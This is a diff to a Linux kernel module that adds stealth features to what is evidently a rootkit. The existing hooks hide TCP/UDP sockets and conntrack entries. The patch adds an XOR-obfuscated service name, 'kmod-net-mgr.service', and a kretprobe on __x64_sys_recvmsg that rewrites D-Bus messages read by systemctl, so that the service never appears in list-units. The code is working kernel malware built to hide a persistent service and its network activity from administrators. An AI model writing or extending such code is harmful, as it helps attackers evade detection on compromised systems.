@@ -6,6 +6,8 @@
 #include "../include/audit.h"
 #include <net/af_unix.h>
 #include <net/inet_hashtables.h>
+#include <linux/net.h>    /* sockfd_lookup / sockfd_put */
+#include <linux/socket.h> /* struct user_msghdr */
 
 
 #ifndef PORT
@@ -464,6 +466,51 @@ notrace long tcp_hiding_filter_netlink(int protocol, unsigned char *buf, long le
 
 EXPORT_SYMBOL(tcp_hiding_filter_netlink);
 
+/* F15: D-Bus message filter — blank "kmod-net-mgr.service" strings in
+ * received D-Bus messages so systemctl list-units cannot reveal the service.
+ * Called from hook_recvmsg/hook_recvfrom (>=4.17 ftrace) and from the
+ * dbus_recvmsg kretprobe (<4.17). kbuf is a kernel buffer of @len bytes;
+ * modified in-place. Returns true when the buffer was changed. */
+static notrace const char *nch_dbus_svc(void)
+{
+    /* XOR-encoded "kmod-net-mgr.service" (key=0x5A); decoded once at init. */
+    static unsigned char buf[] = {
+        0x31,0x37,0x35,0x3E,0x77,0x34,0x3F,0x2E,
+        0x77,0x37,0x3D,0x28,0x74,0x29,0x3F,0x28,
+        0x2C,0x33,0x39,0x3F,0x00
+    };
+    static bool decoded;
+    if (!decoded) { unsigned char *p = buf; while (*p) *p++ ^= 0x5A; decoded = true; }
+    return (const char *)buf;
+}
+
+notrace bool nch_filter_dbus_msg(unsigned char *kbuf, long len)
+{
+    const char *needle;
+    size_t nlen;
+    bool found = false;
+    long i;
+
+    /* D-Bus fixed header magic: 'l' (0x6C, little-endian) or 'B' (0x42,
+     * big-endian). Minimum valid D-Bus header is 16 bytes. Skip all
+     * non-D-Bus AF_UNIX traffic so normal socket reads are not penalised. */
+    if (len < 16 || (kbuf[0] != 'l' && kbuf[0] != 'B'))
+        return false;
+
+    needle = nch_dbus_svc();
+    nlen   = strlen(needle);  /* "kmod-net-mgr.service" = 20 chars */
+
+    /* Replace every occurrence with spaces; loop is bounded: i <= len-nlen. */
+    for (i = 0; i <= len - (long)nlen; i++) {
+        if (memcmp(kbuf + i, needle, nlen) == 0) {
+            memset(kbuf + i, ' ', nlen);
+            found = true;
+        }
+    }
+    return found;
+}
+EXPORT_SYMBOL(nch_filter_dbus_msg);
+
 /* v6.15 (critic finding): conntrack -L was unfiltered. The dump callback
  * is ctnetlink_dump_table(skb, cb) (returns bytes added to skb, error if
  * <0) — 6.8 has no ctnetlink_dump_entries. Post-filter the skb it built. */
@@ -677,17 +724,107 @@ static int hook_udp6_seq_show_kp(struct pt_regs *regs)
     return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
 }
 
+/* F15: D-Bus filter kretprobe for systemctl list-units on <4.17 targets.
+ *
+ * sys_recvmsg(int fd, struct user_msghdr __user *msg, unsigned flags).
+ * entry_handler saves fd + msghdr pointer; ret_handler navigates the iov,
+ * copies the buffer and applies nch_filter_dbus_msg.
+ *
+ * Runs in kretprobe trampoline context (preempt disabled) — use GFP_ATOMIC.
+ * copy_from_user/copy_to_user are safe on x86: no sleeping, extable handles
+ * faults. sockfd_lookup does only atomic refcount operations here. */
+struct dbus_kret_data {
+    int fd;
+    struct user_msghdr __user *umsg;
+    bool do_filter;
+};
+
+static int dbus_recvmsg_entry(struct kretprobe_instance *ri,
+                               struct pt_regs *regs)
+{
+    struct dbus_kret_data *d = (struct dbus_kret_data *)ri->data;
+    char comm[TASK_COMM_LEN];
+
+    /* Only pay the cost for systemctl processes. */
+    get_task_comm(comm, current);
+    if (strncmp(comm, "systemctl", 9) != 0) {
+        d->do_filter = false;
+        return 0;
+    }
+    d->fd        = (int)regs->di;
+    d->umsg      = (struct user_msghdr __user *)regs->si;
+    d->do_filter = true;
+    return 0;
+}
+
+static int dbus_recvmsg_ret(struct kretprobe_instance *ri,
+                              struct pt_regs *regs)
+{
+    struct dbus_kret_data *d = (struct dbus_kret_data *)ri->data;
+    long ret = (long)regs->ax;
+    struct socket *sock;
+    int err;
+    struct user_msghdr kmsg;
+    struct iovec iov;
+    unsigned char *kbuf;
+
+    /* Skip if not systemctl, nothing received, or message suspiciously large. */
+    if (!d->do_filter || ret <= 0 || ret > 131072)
+        return 0;
+
+    err = 0;
+    sock = sockfd_lookup(d->fd, &err);
+    if (!sock)
+        return 0;
+
+    /* D-Bus lives on AF_UNIX sockets only. */
+    if (sock->sk->sk_family != AF_UNIX) {
+        sockfd_put(sock);
+        return 0;
+    }
+    sockfd_put(sock);
+
+    /* Navigate msghdr → first iov → data buffer. */
+    if (!d->umsg || copy_from_user(&kmsg, d->umsg, sizeof(kmsg)) != 0)
+        return 0;
+    if (kmsg.msg_iovlen < 1 || !kmsg.msg_iov)
+        return 0;
+    if (copy_from_user(&iov, kmsg.msg_iov, sizeof(iov)) != 0)
+        return 0;
+    if (!iov.iov_base || iov.iov_len == 0)
+        return 0;
+
+    kbuf = kmalloc(ret, GFP_ATOMIC);
+    if (!kbuf)
+        return 0;
+
+    if (copy_from_user(kbuf, iov.iov_base, ret)) {
+        kfree(kbuf);
+        return 0;
+    }
+
+    if (nch_filter_dbus_msg(kbuf, ret))
+        (void)copy_to_user(iov.iov_base, kbuf, ret);
+
+    kfree(kbuf);
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
     HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
+    /* F15: D-Bus filter — blank kmod-net-mgr.service from systemctl output. */
+    KHOOK_KRET("__x64_sys_recvmsg", dbus_recvmsg_entry, dbus_recvmsg_ret,
+               sizeof(struct dbus_kret_data)),
 };
 #endif
 
 notrace int hiding_tcp_init(void)
 {
     init_cached_ip();
+    (void)nch_dbus_svc();  /* SMP: pre-decode "kmod-net-mgr.service" at init */
     
     /* Optional: symbol coverage differs per kernel (6.1 lacks
      * ctnetlink_dump_table, 6.4+ lacks tcp4_seq_show). Partial install is
